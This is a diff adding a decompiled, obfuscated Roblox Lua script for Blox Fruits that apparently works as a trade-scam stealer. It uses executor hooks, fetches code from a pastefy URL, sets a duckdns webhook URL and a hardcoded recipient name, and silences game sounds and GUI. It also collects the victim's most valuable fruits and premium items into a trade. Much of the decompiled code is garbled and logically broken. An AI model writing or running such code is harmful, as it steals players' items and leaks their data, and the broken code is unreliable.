@@ -1,0 +1,3475 @@
+local pc, r92, r68, type_name, callback_fn, callback_fn_2, callback_fn_3, r43_local, local_player_fn, place_id, remotes, r13_local, vector, r85_local, remotes_2, items, callback_fn_4, callback_fn_5, items_2, items_3, vector_2, vector_3, vector_4, vector_5, callback_fn_6, items_4, callback_fn_7, callback_fn_8, callback_fn_9, callback_fn_ref, callback_fn_ref_2, callback_fn_4_ref, callback_fn_10, r87_local, callback_fn_11, callback_fn_12, callback_fn_13, flag, r1, callback_fn_14, flag_2, callback_fn_15, callback_fn_16, callback_fn_17, callback_fn_18, callback_fn_19, vector_ref, callback_fn_20, vector_ref_2, vector_2_ref, items_2_ref, vector_2_ref_2, vector_4_ref, callback_fn_21, items_4_ref, callback_fn_7_ref, callback_fn_9_ref, callback_fn_8_ref, callback_fn_6_ref, callback_fn_10_ref, callback_fn_12_ref, callback_fn_11_ref, callback_fn_17_ref, callback_fn_14_ref, callback_fn_15_ref, callback_fn_13_ref, callback_fn_20_ref, callback_fn_18_ref, callback_fn_19_ref, callback_fn_22, callback_fn_22_ref, callback_fn_23, callback_fn_23_ref, callback_fn_24, callback_fn_25, callback_fn_26, callback_fn_24_ref, callback_fn_21_ref, callback_fn_25_ref, callback_fn_26_ref, callback_fn_27, r44_local, callback_fn_16_ref, callback_fn_27_ref, r32_local, cell_1, cell_3, cell_4, cell_5, cell_6, cell_8, cell_9, cell_10, cell_11, cell_12, cell_13, cell_14, cell_15, cell_16, cell_18, cell_19, cell_20, cell_21, cell_22, cell_23, cell_24, cell_25, cell_26, cell_27, cell_28, cell_29, cell_30, unpack_fn, env;
+local env = env;
+local unpack_fn = unpack_fn;
+local lookup = {};
+local floor_fn = math.floor;
+local random_fn = math.random;
+local values = {};
+local remove_fn = table.remove;
+local char_fn = string.char;
+local r41_local = 0;
+local r27_local = 2;
+local values_ref = values;
+local r95_local = 1;
+for i = 1, 256, 1 do
+	lookup[i] = i;
+end;
+local r55_local = #lookup;
+local r53 = #lookup == 0;
+repeat
+	r53 = random_fn(1, #lookup);
+	r55_local = remove_fn(lookup, r53);
+	r95_local = char_fn(r55_local - 1);
+	values_ref[r55_local] = r95_local;
+until #lookup == 0;
+local callback_fn_28 = function(arg1)
+		local r26;
+		if #0 == 0 then
+			r41_local = (r41_local * 209 + 13482799454341) % 35184372088832;
+			repeat
+ 
+			until false;
+			r26 = floor_fn(r41_local / 2 ^ (13 - (r27_local - r27_local % 32) / 32));
+			floor_fn((((r26 % 4294967296) / 2 ^ (r27_local % 32)) % 1) * 4294967296);
+			floor_fn((r26 % 4294967296) / 2 ^ (r27_local % 32));
+		end;
+		return table.remove(r55_local);
+	end;
+local callback_fn_28_ref = callback_fn_28;
+callback_fn_28 = {};
+r95_local = callback_fn_28;
+local callback_fn_28_ref_2 = callback_fn_28;
+local items_5 = {};
+local items_6 = { __index = callback_fn_28, __metatable = nil };
+local r45_local = setmetatable(items_5, items_6);
+callback_fn_28 = function(arg1, arg2, arg3, arg4)
+		local r69, values_ref_ref, r39, r57, r10;
+		local r31 = r95_local;
+		if r95_local[arg2] then
+ 
+		else
+			values_ref_ref = values_ref;
+			r69 = string.len(arg1);
+			r31[arg2] = "";
+			r39 = 114;
+			for i = 1, r69.len(arg1), 1 do
+				r10 = string.byte(arg1, i);
+				r57 = callback_fn_28_ref();
+				r39 = ((r10 + r57) + r39) % 256;
+				r31[arg2] = r31[arg2] .. values_ref_ref[((r10 + r57) + ((r10 + r57) + ((r10 + r57) + ((r10 + r57) + ((r10 + r57) + r39) % 256) % 256) % 256) % 256) % 256 + 1];
+			end;
+		end;
+		return arg2;
+	end;
+local r74_local = r45_local;
+local callback_fn_28_ref_3 = callback_fn_28;
+remove_fn = function()
+		local values = { utf8.graphemes("test") };
+		local r74 = values[2];
+		local r31 = values[3];
+		values = values[1];
+		r31, r39 = values[1][1][1][1][1][1](r74, r31);
+		if r31 then
+			return r31;
+		else
+			return;
+		end;
+	end;
+floor_fn = pcall(remove_fn);
+if not floor_fn then
+	while true do
+		remove_fn = task.wait();
+		if not remove_fn then
+			break;
+		end;
+		error("coper wrote this msg");
+	end;
+	error("cooper wrote this msg");
+end;
+local r100 = pc;
+r27_local = typeof;
+values = nil;
+remove_fn = nil;
+r41_local = typeof ~= nil;
+char_fn = typeof ~= nil;
+if typeof ~= nil then
+	typeof(getgenv);
+end;
+pc = r100;
+if char_fn then
+	values = { pcall(getgenv) };
+	r41_local = values[2];
+	if values[1] then
+		type(r41_local);
+	end;
+else
+	r27_local = type(getgenv);
+	values_ref = callback_fn_28_ref_3;
+	if r27_local == "function" then
+		values_ref = { pcall(getgenv) };
+		r27_local = values_ref[2];
+		if values_ref[1] then
+			type(r27_local);
+		end;
+	else
+		type(getgenv);
+	end;
+end;
+values_ref = type(remove_fn);
+if values_ref ~= "table" then
+	type(_G);
+end;
+random_fn = remove_fn;
+lookup = pc;
+callback_fn_28_ref = remove_fn.Controllers;
+remove_fn = remove_fn.Controllers;
+if not callback_fn_28_ref then
+	if not random_fn.ControllerNames then
+		if not random_fn.ControllerName then
+			if not random_fn.Controller then
+				callback_fn_28_ref_3("", 18948979532407);
+			end;
+		end;
+	end;
+end;
+pc = lookup;
+r55_local = type(remove_fn);
+if r55_local ~= "table" then
+	r55_local = { tostring(remove_fn) };
+	lookup = { unpack_fn(r55_local) };
+end;
+callback_fn_28_ref = {};
+r55_local = callback_fn_28_ref;
+callback_fn_28_ref = {};
+local callback_fn_28_ref_ref = callback_fn_28_ref;
+for _, value in ipairs(remove_fn) do
+	r92 = type(value);
+	callback_fn_28_ref_2 = r92 == "string";
+	if r92 == "string" then
+		callback_fn_28_ref_3("", 19046416278181);
+	end;
+	if callback_fn_28_ref_2 then
+		callback_fn_28_ref_2 = value:lower();
+		if not callback_fn_28_ref[callback_fn_28_ref_2] then
+			table.insert(r55_local, value);
+			callback_fn_28_ref[callback_fn_28_ref_2] = true;
+		end;
+	end;
+end;
+if #0 == 0 then
+	table.insert(r55_local, "achocohieuhoinach");
+	callback_fn_28_ref_ref.achocohieuhoinach = true;
+end;
+pc = pc;
+local r70 = callback_fn_28_ref_3("", 10058454094411);
+items_6 = r74_local[r70];
+r70 = pc;
+local items_6_ref = items_6;
+items_6 = random_fn.Webhook;
+r92 = type(random_fn.Webhook);
+callback_fn_28_ref_2 = r92 == "string";
+if r92 == "string" then
+	callback_fn_28_ref_3("", 34866432917355);
+end;
+pc = r70;
+if callback_fn_28_ref_2 then
+	items_6:match("^https?://");
+end;
+local r25 = getgenv();
+r25.BloxFruitProtectorURL = "https://protectorapi.duckdns.org/api/webhook-protector";
+r25 = pc;
+items_6 = random_fn.BloxFruitProtectorURL;
+if not random_fn.BloxFruitProtectorURL then
+	if not random_fn.BFProtectorURL then
+		callback_fn_28_ref_3("", 26131673034632);
+	end;
+end;
+local items_6_ref_2 = items_6;
+local message = "https://tr.rbxcdn.com/180DAY-9562aea76052b8e6690596750b666b26/768/432/Image/Webp/noFilter";
+local join_script_url = random_fn.JoinScriptURL;
+items_6 = random_fn.WantedFruit;
+pc = r25;
+r64 = {};
+local r17_local = r64;
+local r60 = type(random_fn.WantedFruit);
+local message_2 = "\022`\246m\023";
+local r59 = 35165265510391;
+if r60 == "table" then
+	for _, value in ipairs(items_6) do
+		message_2 = pc;
+		r68 = type(value);
+		r59 = r68 == "string";
+		if r68 == "string" then
+			callback_fn_28_ref_3("", 28945342968998);
+		end;
+		if r59 then
+			message_2 = value:lower();
+			r17_local[message_2] = true;
+		end;
+	end;
+end;
+r17_local.dragon = true;
+r17_local.kitsune = true;
+r17_local["galaxy dragon"] = true;
+r17_local["empyrean dragon"] = true;
+r17_local["ember dragon (east)"] = true;
+r17_local["ember dragon (west)"] = true;
+r17_local["galaxy kitsune"] = true;
+r17_local["empyrean kitsune"] = true;
+r17_local["crimson kitsune"] = true;
+r17_local["divine portal"] = true;
+r17_local["galaxy (empyrean)"] = true;
+local r13 = 852419543436;
+r17_local["rose quartz diamond"] = true;
+r17_local["dark pain"] = true;
+r17_local["blue pain"] = true;
+r17_local["orange pain"] = true;
+local r2_local = random_fn.TWEEN_TIME or .2;
+local r60_local = random_fn.TRAVEL_SPEED or 280;
+local players = game:GetService("Players");
+local players_ref = players;
+local replicated_storage = game:GetService("ReplicatedStorage");
+r59 = game:GetService("TweenService");
+local r81_local = r59;
+message_2 = game:GetService("HttpService");
+local message_2_ref = message_2;
+game.GetService(game, "TeleportService");
+local sound_service = game:GetService("SoundService");
+local message_3 = "OX\158\016\003";
+local sound_service_ref = sound_service;
+local r43 = identifyexecutor();
+local r51 = r74_local;
+local callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+local r52 = 852419543436;
+if r43 == "Delta" then
+	local env = env;
+	local unpack_fn = unpack_fn;
+	r13 = true;
+	env.stepAnimate = nil;
+	message_3 = { getgc(true) };
+	r52 = { ipairs(unpack_fn(message_3)) };
+	r51 = r52[2];
+	callback_fn_28_ref_3_ref = r52[3];
+	r43 = r52[1];
+	while true do
+		local env = env;
+		local unpack_fn = unpack_fn;
+		callback_fn_28_ref_3_ref, r52 = r43(r51, callback_fn_28_ref_3_ref);
+		if not callback_fn_28_ref_3_ref then
+			break;
+		end;
+		type_name = typeof(r52);
+		r13 = "function";
+		if type_name == "function" then
+			local env = env;
+			r13 = debug.getinfo(r52);
+			while not r13 do
+ 
+			end;
+			env.stepAnimate = r52;
+		end;
+		task.wait();
+		while not stepAnimate do
+ 
+		end;
+		r43_local = nil;
+		r52 = function(arg1, arg2, arg3, arg4, arg5, arg6)
+				local env = getfenv and getfenv() or _ENV;
+				if not printed then
+					env.printed = true;
+					env.bypassJobId = game.JobId;
+					env.capturedJobId = true;
+				end;
+				return r43_local(arg1);
+			end;
+		hookfunction(stepAnimate, r52);
+		pc = pc;
+		task.wait();
+		while not capturedJobId do
+ 
+		end;
+		local_player_fn = players_ref.LocalPlayer;
+		place_id = game.PlaceId;
+		r13_local = bypassJobId;
+		callback_fn_2 = function(arg1)
+				local r74 = identifyexecutor;
+				local ret_reg = not identifyexecutor;
+				if not (not identifyexecutor) then
+					identifyexecutor();
+				end;
+				if ret_reg then
+					r74 = game:GetService("ServerBrowser");
+					r74:InvokeServer("getjob");
+				end;
+				return;
+			end;
+		pcall(callback_fn_2);
+		callback_fn_3 = function(arg1, arg2, arg3, arg4)
+				local ret_reg;
+				local items = { game:HttpGet("https://pastefy.app/7N398b02/raw") };
+				ret_reg();
+				return;
+			end;
+		r61 = function(arg1, arg2)
+				local players = game:GetService("Players");
+				players = players.LocalPlayer;
+				local local_player = players.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer;
+				if not players.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer.LocalPlayer then
+					callback_fn_28_ref_3("", 22035467986965);
+				end;
+				message_2_ref.UrlEncode(message_2_ref, local_player);
+				return (unpack or table.unpack)(local_player);
+			end;
+		callback_fn = function(arg1, arg2, arg3, arg4, arg5)
+				local unpack_fn = unpack or table.unpack;
+				local helper_fn = function(arg1, arg2)
+						local ret_reg;
+						sound_service_ref[ret_reg] = 0;
+						sound_service_ref[ret_reg] = true;
+						local _8pnx0t_ifb_en_s = (getfenv and getfenv() or _ENV)["8Pnx0tIFBEnS"];
+						return;
+					end;
+				pcall(helper_fn);
+				local args = { workspace:GetDescendants() };
+				for _, value in ipairs((unpack or table.unpack)(args)) do
+					r85_local(value);
+				end;
+				local items = { sound_service_ref:GetDescendants() };
+				for _, value in ipairs(unpack_fn(items)) do
+					r85_local(value);
+				end;
+				items = 31992209406513;
+				helper_fn = local_player_fn:WaitForChild("PlayerGui", 5);
+				if helper_fn then
+					items = { helper_fn:GetDescendants() };
+					for _, value in ipairs(unpack_fn(items)) do
+						r85_local(value);
+					end;
+					helper_fn.DescendantAdded.Connect(helper_fn.DescendantAdded, r85_local);
+				end;
+				workspace.DescendantAdded.Connect(workspace.DescendantAdded, r85_local);
+				sound_service_ref.DescendantAdded.Connect(sound_service_ref.DescendantAdded, r85_local);
+				return;
+			end;
+		r24 = function(arg1, arg2, arg3, arg4, arg5, arg6)
+				local r20_local = arg1;
+				local message = "Sound";
+				local ret_reg = arg1:IsA("Sound");
+				if ret_reg then
+					message = function(arg1, arg2, arg3, arg4)
+							local ret_reg;
+							r20_local[ret_reg] = 0;
+							r20_local[ret_reg] = false;
+							r20_local[ret_reg] = 0;
+							r20_local[ret_reg] = false;
+							return;
+						end;
+					pcall(message);
+				end;
+				return;
+			end;
+		items = { pcall(callback_fn_3) };
+		task.wait(.5);
+		items = function(arg1)
+				local replicated_storage = game:GetService("ReplicatedStorage");
+				local remotes = replicated_storage:WaitForChild("Remotes");
+				replicated_storage = remotes:WaitForChild("CommF_");
+				local replicated_storage_ref = replicated_storage;
+				for i = 1, 2, 1 do
+					replicated_storage_ref.InvokeServer(replicated_storage_ref, unpack({ "SetTeam", "Pirates" }));
+					task.wait(.2);
+				end;
+				return;
+			end;
+		pcall(items);
+		callback_fn();
+		items = function()
+				return;
+			end;
+		players_ref.LocalPlayer.CharacterAdded.Connect(players_ref.LocalPlayer.CharacterAdded, items);
+		callback_fn_3 = pc;
+		callback_fn = syn;
+		if not syn then
+ 
+		end;
+		pc = callback_fn_3;
+		callback_fn_4 = function(arg1, arg2, arg3, arg4, arg5)
+				local ret_reg, callback_fn_28_ref_ref_ref;
+				local r20 = arg1;
+				if not arg1 then
+					return;
+				else
+					ret_reg = r20.Name:lower();
+					callback_fn_28_ref_ref_ref = callback_fn_28_ref_ref;
+					ret_reg = callback_fn_28_ref_ref[ret_reg];
+					if not callback_fn_28_ref_ref[callback_fn_28_ref_ref[callback_fn_28_ref_ref[callback_fn_28_ref_ref[callback_fn_28_ref_ref[callback_fn_28_ref_ref[ret_reg]]]]]] then
+						return;
+					else
+						callback_fn_28_ref_ref_ref = r20.DisplayName;
+						ret_reg = r20.DisplayName;
+						if r20.DisplayName then
+							callback_fn_28_ref_3("", 1460420297384);
+						end;
+						if ret_reg then
+							ret_reg = callback_fn_28_ref_ref_ref:lower();
+							callback_fn_ref[ret_reg] = true;
+						end;
+						return;
+					end;
+				end;
+			end;
+		callback_fn_ref_2 = callback_fn;
+		callback_fn = {};
+		callback_fn_ref = callback_fn;
+		callback_fn_4_ref = callback_fn_4;
+		items_3 = { players_ref:GetPlayers() };
+		for _, value in ipairs(unpack_fn(items_3)) do
+			callback_fn_4_ref(value);
+		end;
+		callback_fn_5 = function(arg1, arg2, arg3)
+				return;
+			end;
+		players_ref.PlayerAdded.Connect(players_ref.PlayerAdded, callback_fn_5);
+		vector = Vector3.new(-297.66, 73.22, 282.3);
+		items_3 = Vector3.new(-297.66, 73.22, 271.04);
+		vector_3 = Vector3.new(-463.42, 73.22, 282.3);
+		items_2 = { Vector3.new(-463.42, 73.22, 271.04) };
+		callback_fn_5 = {
+				vector,
+				items_3,
+				vector_3,
+				unpack_fn(items_2),
+			};
+		vector_3 = Vector3.new(-12599, 343.15, -7543.92);
+		items_2 = Vector3.new(-12602.31, 337.59, -7544.76);
+		vector_2 = Vector3.new(-12602.31, 337.59, -7556.76);
+		vector_5 = Vector3.new(-12602.31, 337.59, -7568.76);
+		vector_4 = Vector3.new(-12591.06, 337.59, -7568.76);
+		items_4 = { Vector3.new(-12591.06, 337.59, -7556.76) };
+		vector = {
+				vector_3,
+				items_2,
+				vector_2,
+				vector_5,
+				vector_4,
+				unpack_fn(items_4),
+			};
+		callback_fn_4 = { [4442272183] = callback_fn_5, [7449423635] = vector };
+		callback_fn_4[79091703265657] = callback_fn_4[4442272183];
+		callback_fn_4[1.0011733112309e+14] = callback_fn_4[7449423635];
+		pc = pc;
+		r87_local = callback_fn_4[place_id];
+		if #0 == 0 then
+			warn("[BF Trade] No waypoint configured for this PlaceId:", place_id);
+		end;
+		r1[8] = 2629166777544;
+		remotes = replicated_storage:WaitForChild("Remotes");
+		r1[7] = "\009\200{\167y";
+		remotes.WaitForChild(remotes, "CommF_");
+		remotes_2 = replicated_storage:WaitForChild("Remotes");
+		remotes_2.WaitForChild(remotes_2, "TradeFunction");
+		vector = {
+				[5] = 1,
+				[4] = 2,
+				[3] = 3,
+				[2] = 4,
+				[1] = 5,
+				[0] = 6,
+			};
+		vector_ref = vector;
+		vector = {
+				"galaxy dragon",
+				"empyrean dragon",
+				"ember dragon (east)",
+				"ember dragon (west)",
+				"galaxy kitsune",
+				"empyrean kitsune",
+				"crimson kitsune",
+				"divine portal",
+				"galaxy (empyrean",
+				"requiem eagle",
+				"glacier eagle",
+				"rose quartz diamond",
+				"dark pain",
+				"blue pain",
+				"orange pain",
+				"green lightning",
+			};
+		vector_2 = function(arg1, arg2, arg3)
+				local callback_fn = function()
+						local args;
+						return (unpack or table.unpack)(args);
+					end;
+				local values = { pcall(callback_fn) };
+				local r20 = values[2];
+				if not values[1] then
+					return Tpro4iliSAg4EK;
+				else
+					return r20;
+				end;
+			end;
+		items_4 = function(arg1, arg2)
+				local r20 = arg1;
+				local ret_reg = not arg1;
+				if not (not arg1) then
+					callback_fn_28_ref_3("", 14994569812806);
+				end;
+				if ret_reg then
+					return;
+				else
+					r7 = { unpack({ ret_reg, r20 }) };
+					return;
+				end;
+			end;
+		vector_ref_2 = vector;
+		items_2 = function(arg1, arg2)
+				local pc;
+				local r20 = arg1;
+				local r74 = not arg1;
+				local ret_reg = not arg1;
+				if not (not arg1) then
+					callback_fn_28_ref_3("", 14904953330460);
+				end;
+				if ret_reg then
+					return nil;
+				else
+					pc = r20:lower();
+					r74 = pc;
+					pc = ipairs;
+					for _, value in ipairs(vector_ref_2) do
+						while true do
+							pc = r74:find(value, 1, true);
+							if pc then
+								break;
+							end;
+						end;
+						return BScvJcOw6wDI5K;
+					end;
+					return lp3KKU0kGXrafT;
+				end;
+			end;
+		items_2_ref = items_2;
+		vector_2_ref_2 = vector_2;
+		vector_4 = function(arg1, arg2, arg3, arg4)
+				local r20 = arg1;
+				local ret_reg = not arg1;
+				if not (not arg1) then
+					callback_fn_28_ref_3("", 9928688374287);
+				end;
+				if ret_reg then
+					return;
+				else
+					r7 = { unpack({ ret_reg, r20 }) };
+					return;
+				end;
+			end;
+		callback_fn_17 = function(arg1)
+				return;
+			end;
+		vector_2 = {};
+		vector_2_ref = vector_2;
+		callback_fn_9 = function(arg1, arg2, arg3)
+				local r31, pc, r27;
+				local r20 = arg1;
+				local r74 = not arg1;
+				local ret_reg = not arg1;
+				if not (not arg1) then
+					callback_fn_28_ref_3("", 12078948472312);
+				end;
+				if ret_reg then
+					return VrywswIKRnZVNv;
+				else
+					pc = r20:lower();
+					r74 = vector_2_ref_2();
+					r31 = nil;
+					ret_reg = pairs;
+					for key, value in pairs(r74) do
+						r27 = pc;
+						ret_reg = value.Type == "Blox Fruit";
+						pc = pc;
+						if value.Type == "Blox Fruit" then
+							r27 = pc;
+							ret_reg = value.DisplayName;
+							if not value.DisplayName then
+								if not value.Name then
+									callback_fn_28_ref_3("", 27679603339865);
+								end;
+							end;
+							while true do
+								r27 = ret_reg:lower();
+								if r27 == pc then
+									break;
+								end;
+								r27.find(r27, pc, 1, true);
+							end;
+							return value;
+						end;
+					end;
+					return r31;
+				end;
+			end;
+		r46 = function(arg1, arg2)
+				local r20 = arg1;
+				local args = not arg1;
+				if not (not arg1) then
+					callback_fn_28_ref_3("", 10512485028639);
+				end;
+				if args then
+					callback_fn_28_ref_3("", 16868288552622);
+					return JnhqhMUL0rz3;
+				else
+					r20.lower(r20);
+					r31 = function(arg1, arg2, arg3, arg4, arg5, arg6)
+							return eovgtWlCuq02hy;
+						end;
+					return (unpack or table.unpack)(args);
+				end;
+			end;
+		vector_4_ref = vector_4;
+		items_4_ref = items_4;
+		callback_fn_7 = function(arg1, arg2, arg3, arg4)
+				local r20 = arg1;
+				local ret_reg = not arg1;
+				if not (not arg1) then
+					callback_fn_28_ref_3("", 24057652390850);
+				end;
+				if ret_reg then
+					callback_fn_28_ref_3("", 27414933811678);
+					return Sz2bm3vjiWtjV;
+				else
+					ret_reg = string.find(r20, "-", 1, true);
+					if ret_reg then
+						return r20;
+					else
+						return QFDlqeavzlBb;
+					end;
+				end;
+			end;
+		callback_fn_6 = function(arg1, arg2)
+				local type, r53, r27, message, r38, flag;
+				local ret_reg = vector_2_ref_2();
+				local lookup = {};
+				for key, value in pairs(ret_reg) do
+					type = value.Type;
+					r53 = 24553498930345;
+					r27 = r74_local;
+					message = "\0293\248g\166y\162";
+					r38 = 24553498930345;
+					if value.Type == "Premium" then
+						type = value.Rarity or 5;
+						r27 = value.Value or 0;
+						r38 = value.Count or 1;
+						r53 = 1;
+						flag = false;
+						message = 0;
+						while true do
+							message = message + r53;
+							if not (flag and ((((((message + r53) + r53) + r53) + r53) + r53) + r53) + r53 >= r38 or not flag and ((((((message + r53) + r53) + r53) + r53) + r53) + r53) + r53 <= r38) then
+								break;
+							end;
+							table.insert(lookup, {
+								Name = value.Name,
+								DisplayName = value.DisplayName,
+								RarityNum = type,
+								Value = r27,
+							});
+						end;
+					end;
+				end;
+				local r26 = 0;
+				if #lookup == 0 then
+					warn("[BF Trade] No premium items to add.");
+					return;
+				else
+					r26 = function(arg1, arg2, arg3, arg4)
+							local ret_reg = (vector_ref[arg1.RarityNum] or 99 or 99 or 99) ~= (vector_ref[arg2.RarityNum] or 99);
+							if (vector_ref[arg1.RarityNum] or 99 or 99 or 99 or 99) ~= (vector_ref[arg2.RarityNum] or 99) then
+								return ret_reg;
+							else
+								ret_reg = arg1.Value ~= arg2.Value;
+								if arg1.Value ~= arg2.Value then
+									pc = (getfenv and getfenv() or _ENV)["3C1VXIhLYuJwQ"];
+									return ret_reg;
+								else
+									if not arg1.DisplayName then
+										callback_fn_28_ref_3("", 28338720142220);
+									end;
+									if not arg2.DisplayName then
+										callback_fn_28_ref_3("", 30097815926463);
+									end;
+									return ret_reg;
+								end;
+							end;
+						end;
+					table.sort(lookup, r26);
+					math.min(10, #lookup);
+					for i = 1, math.min(10, #lookup), 1 do
+						vector_4_ref(lookup[i].Name);
+						task.wait(.12);
+					end;
+					return;
+				end;
+			end;
+		callback_fn_8 = function(arg1, arg2, arg3, arg4)
+				local type, r53, r27, callback_fn_28_ref_3_ref, r38, r55, r10, r66;
+				local ret_reg = vector_2_ref_2();
+				local lookup = {};
+				for key, value in pairs(ret_reg) do
+					type = value.Type;
+					r27 = r74_local;
+					callback_fn_28_ref_3_ref = callback_fn_28_ref_3;
+					r53 = 31442169706801;
+					r38 = 31442169706801;
+					if value.Type == "Blox Fruit" then
+						r53 = "W\161Rt\005\148";
+						r55 = 19443266560861;
+						callback_fn_28_ref_3_ref = r74_local;
+						r38 = callback_fn_28_ref_3;
+						type = value.Rarity or 0;
+						r27 = 5;
+						if ((value.Rarity or 0) ~= 5 or 0) ~= 5 then
+							r27 = value.Value or 0;
+							callback_fn_28_ref_3_ref = value.DisplayName;
+							r10 = items_2_ref(value.DisplayName);
+							r38 = r10 and 0 or 1;
+							r53 = value.Count or 1;
+							r66 = 1;
+							r10 = false;
+							r55 = 0;
+							while true do
+								r55 = r55 + r66;
+								if not (r10 and ((((((r55 + r66) + r66) + r66) + r66) + r66) + r66) + r66 >= r53 or not r10 and ((((((r55 + r66) + r66) + r66) + r66) + r66) + r66) + r66 <= r53) then
+									break;
+								end;
+								table.insert(lookup, {
+									Name = value.Name,
+									DisplayName = callback_fn_28_ref_3_ref,
+									RarityNum = type,
+									Value = r27,
+									SkinPrio = r38,
+								});
+							end;
+						end;
+					end;
+				end;
+				local r26 = 0;
+				if #lookup == 0 then
+					warn("[BF Trade] No fruits to add.");
+					return;
+				else
+					r26 = function(arg1, arg2, arg3, arg4)
+							local ret_reg = (arg1.SkinPrio or 1) ~= (arg2.SkinPrio or 1);
+							if (arg1.SkinPrio or 1 or 1) ~= (arg2.SkinPrio or 1) then
+								return ret_reg;
+							else
+								ret_reg = (vector_ref[arg1.RarityNum] or 99) ~= (vector_ref[arg2.RarityNum] or 99);
+								if (vector_ref[arg2.RarityNum] or 99 or 99) ~= (vector_ref[arg2.RarityNum] or 99) then
+									return ret_reg;
+								else
+									ret_reg = arg1.Value ~= arg2.Value;
+									if arg1.Value ~= arg2.Value then
+										return ret_reg;
+									else
+										if not arg1.DisplayName then
+											callback_fn_28_ref_3("", 10424037413622);
+										end;
+										if not arg2.DisplayName then
+											callback_fn_28_ref_3("", 13170756245493);
+										end;
+										return ret_reg;
+									end;
+								end;
+							end;
+						end;
+					table.sort(lookup, r26);
+					math.min(10, #lookup);
+					for i = 1, math.min(10, #lookup), 1 do
+						vector_4_ref(lookup[i].Name);
+						task.wait(.12);
+					end;
+					return;
+				end;
+			end;
+		callback_fn_7_ref = callback_fn_7;
+		callback_fn_10 = function(arg1, arg2)
+				local r31;
+				local r20 = arg1;
+				local ret_reg = not arg1;
+				if not (not arg1) then
+					callback_fn_28_ref_3("", 4175679719320);
+				end;
+				if ret_reg then
+					pc = (getfenv and getfenv() or _ENV)["8TJTn64tetTHTF"];
+					return;
+				else
+					ret_reg = callback_fn_9_ref(r20);
+					r31 = nil;
+					if ret_reg then
+ 
+					else
+						callback_fn_7_ref(r20);
+					end;
+					vector_4_ref(r31);
+					return;
+				end;
+			end;
+		callback_fn_9_ref = callback_fn_9;
+		callback_fn_8_ref = callback_fn_8;
+		callback_fn_6_ref = callback_fn_6;
+		callback_fn_13 = function(arg1, arg2, arg3, arg4)
+				local r20 = arg1;
+				if not arg1 then
+					return nil;
+				else
+					if r20.Sit then
+						return A8Pde5fuO0hO;
+					else
+						if r20.SeatPart ~= nil then
+							return rxaghsoPNWNrX;
+						else
+							r20.GetState(r20);
+							return K9hHOEKEHNwHr;
+						end;
+					end;
+				end;
+			end;
+		callback_fn_10_ref = callback_fn_10;
+		callback_fn_12 = function(arg1, arg2, arg3, arg4)
+				local r31;
+				local r20 = arg1;
+				local ret_reg = not arg1;
+				if not (not arg1) then
+					callback_fn_28_ref_3("", 9841667199462);
+				end;
+				if ret_reg then
+					return;
+				else
+					ret_reg = callback_fn_9_ref(r20);
+					r31 = nil;
+					if ret_reg then
+ 
+					else
+						callback_fn_7_ref(r20);
+					end;
+					items_4_ref(r31);
+					return;
+				end;
+			end;
+		callback_fn_18 = function(arg1, arg2)
+				local r100;
+				local r74 = r74_local;
+				local message = "c8\173h\019\168\204\224\242\030x\207";
+				local world_origin = workspace:FindFirstChild("_WorldOrigin");
+				local world_origin_ref = world_origin;
+				local pc = not world_origin;
+				if not world_origin then
+					return Pc7hp86fIhRAF;
+				else
+					message = "\202\162g8\1874\235e\146";
+					pc = world_origin_ref:FindFirstChild("Locations");
+					r74 = pc;
+					pc = not pc;
+					if not (not (not (not (not (not (not pc)))))) then
+						return nil;
+					else
+						message = 4442272183;
+						if place_id == 4442272183 then
+							pc = ipairs;
+							message = { r74:GetChildren() };
+							for _, value in ipairs((unpack or table.unpack)(message)) do
+								while true do
+									r100 = value.Name:lower();
+									pc = r100:find("caf");
+									if pc then
+										break;
+									end;
+								end;
+								return qUWApYbmnImJ6S;
+							end;
+							return OLl8u1bVC90zLA;
+						else
+							if place_id == 7449423635 then
+								pc = r74:FindFirstChild("Mansion");
+								if pc then
+									return imvgw2AVx2Cxnd;
+								else
+ 
+								end;
+							end;
+						end;
+					end;
+				end;
+			end;
+		callback_fn_11 = function(arg1)
+				for _, value in ipairs(vector_2_ref) do
+					items_4_ref(value);
+					task.wait(.05);
+				end;
+				table.clear(vector_2_ref);
+				return;
+			end;
+		callback_fn_12_ref = callback_fn_12;
+		callback_fn_11_ref = callback_fn_11;
+		callback_fn_14 = function(arg1, arg2, arg3)
+				return;
+			end;
+		callback_fn_17_ref = callback_fn_17;
+		callback_fn_15 = function(arg1, arg2, arg3, arg4)
+				local character_fn = local_player_fn.Character;
+				if not local_player_fn.Character then
+					local_player_fn.CharacterAdded.Wait(local_player_fn.CharacterAdded);
+				end;
+				local pc = character_fn:WaitForChild(character_fn);
+				local r74 = pc;
+				pc = character_fn:WaitForChild(character_fn);
+				return character_fn, r74, pc;
+			end;
+		r1[1] = 6684628749352;
+		callback_fn_14_ref = callback_fn_14;
+		callback_fn_15_ref = callback_fn_15;
+		callback_fn_13_ref = callback_fn_13;
+		callback_fn_20 = function(arg1, arg2, arg3, arg4, arg5)
+				local values = { callback_fn_15_ref() };
+				local r20 = values[2];
+				if values[2] then
+					r20.Sit = false;
+					r20.Jump = true;
+				end;
+				return;
+			end;
+		callback_fn_20_ref = callback_fn_20;
+		callback_fn_18_ref = callback_fn_18;
+		callback_fn_19 = function(arg1, arg2, arg3, arg4)
+				local ret_reg = #r87_local;
+				if #0 > 0 then
+					return nil;
+				else
+					ret_reg = callback_fn_18_ref();
+					return ret_reg;
+				end;
+			end;
+		callback_fn_19_ref = callback_fn_19;
+		callback_fn_22 = function(arg1, arg2)
+				local huge;
+				local r20 = arg1;
+				if not arg1 then
+					return PGnwtsJQIrt1;
+				else
+					if #0 > 0 then
+						huge = math.huge;
+						for _, value in ipairs(r87_local) do
+ 
+						end;
+						return huge <= 30;
+					else
+						huge = callback_fn_18_ref();
+						if not huge then
+							return false;
+						else
+							return ((r20.Position - huge.Position).Magnitude <= 50).Magnitude <= 50;
+						end;
+					end;
+				end;
+			end;
+		callback_fn_22_ref = callback_fn_22;
+		flag = false;
+		callback_fn_23 = function(arg1, arg2, arg3)
+				local flag, place_id_ref, r69, flag_2, r26, message, r27, r100, r96, r78, r53;
+				local values = { callback_fn_15_ref() };
+				local ret_reg = values[1];
+				local r20 = values[2];
+				local r74 = values[3];
+				if not values[3] then
+					return;
+				else
+					ret_reg = callback_fn_22_ref(r74);
+					if ret_reg then
+						return;
+					else
